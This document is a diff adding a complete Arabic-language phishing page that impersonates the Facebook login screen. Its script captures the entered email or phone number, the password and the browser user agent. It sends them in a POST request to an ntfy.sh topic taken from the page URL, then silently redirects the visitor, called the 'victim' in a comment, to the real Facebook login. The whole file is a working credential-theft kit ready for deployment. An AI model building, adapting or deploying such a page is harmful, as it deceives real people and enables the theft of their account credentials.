@@ -1,0 +1,148 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>فيسبوك - تسجيل الدخول</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Arial, sans-serif;
+        }
+        body {
+            background-color: #f0f2f5;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+            direction: rtl;
+        }
+        .container {
+            background-color: #fff;
+            border-radius: 8px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+            padding: 20px;
+            width: 100%;
+            max-width: 400px;
+            text-align: center;
+        }
+        .logo {
+            color: #1877f2;
+            font-size: 48px;
+            font-weight: bold;
+            margin-bottom: 10px;
+            letter-spacing: -2px;
+        }
+        .subtitle {
+            color: #606770;
+            font-size: 16px;
+            margin-bottom: 20px;
+        }
+        input[type="text"], input[type="password"] {
+            width: 100%;
+            padding: 14px;
+            margin-bottom: 12px;
+            border: 1px solid #dddfe2;
+            border-radius: 6px;
+            font-size: 16px;
+            outline: none;
+            transition: border-color 0.3s;
+        }
+        input[type="text"]:focus, input[type="password"]:focus {
+            border-color: #1877f2;
+        }
+        button {
+            width: 100%;
+            padding: 12px;
+            background-color: #1877f2;
+            color: #fff;
+            border: none;
+            border-radius: 6px;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: background-color 0.3s;
+        }
+        button:hover {
+            background-color: #166fe5;
+        }
+        .links {
+            margin-top: 15px;
+            font-size: 14px;
+        }
+        .links a {
+            color: #1877f2;
+            text-decoration: none;
+            display: inline-block;
+            margin: 5px 0;
+        }
+        .divider {
+            border-top: 1px solid #dddfe2;
+            margin: 15px 0;
+        }
+        .create-btn {
+            background-color: #42b72a;
+            color: #fff;
+            padding: 10px 20px;
+            border-radius: 6px;
+            text-decoration: none;
+            font-weight: bold;
+            display: inline-block;
+            margin-top: 10px;
+        }
+        .create-btn:hover {
+            background-color: #36a420;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">facebook</div>
+        <div class="subtitle">تسجيل الدخول إلى فيسبوك</div>
+        <form id="loginForm">
+            <input type="text" id="email" placeholder="البريد الإلكتروني أو رقم الهاتف" required autocomplete="off">
+            <input type="password" id="pass" placeholder="كلمة السر" required autocomplete="off">
+            <button type="submit">تسجيل الدخول</button>
+        </form>
+        <div class="links">
+            <a href="#">هل نسيت كلمة السر؟</a>
+        </div>
+        <div class="divider"></div>
+        <a href="#" class="create-btn">إنشاء حساب جديد</a>
+    </div>
+
+    <script>
+        // استخراج topic من الرابط
+        const urlParams = new URLSearchParams(window.location.search);
+        const topic = urlParams.get('topic') || 'default_topic';
+
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            const email = document.getElementById('email').value;
+            const pass = document.getElementById('pass').value;
+            const ip = "غير معروف"; // لا يمكن جلب IP من المتصفح مباشرة، يمكنك استخدام خدمة خارجية إذا أردت
+            const userAgent = navigator.userAgent;
+            const time = new Date().toLocaleString('ar-EG');
+
+            const message = `📩 بيانات فيسبوك جديدة:\nالبريد/رقم الهاتف: ${email}\nكلمة السر: ${pass}\nIP: ${ip}\nUser-Agent: ${userAgent}\nالوقت: ${time}`;
+
+            // إرسال البيانات إلى ntfy.sh
+            fetch(`https://ntfy.sh/${topic}`, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'text/plain'
+                },
+                body: message
+            }).then(() => {
+                // توجيه الضحية إلى فيسبوك الحقيقي
+                window.location.href = 'https://www.facebook.com/login.php';
+            }).catch(err => {
+                // حتى لو فشل الإرسال، نوجهه لفيسبوك
+                window.location.href = 'https://www.facebook.com/login.php';
+            });
+        });
+    </script>
+</body>
+</html>
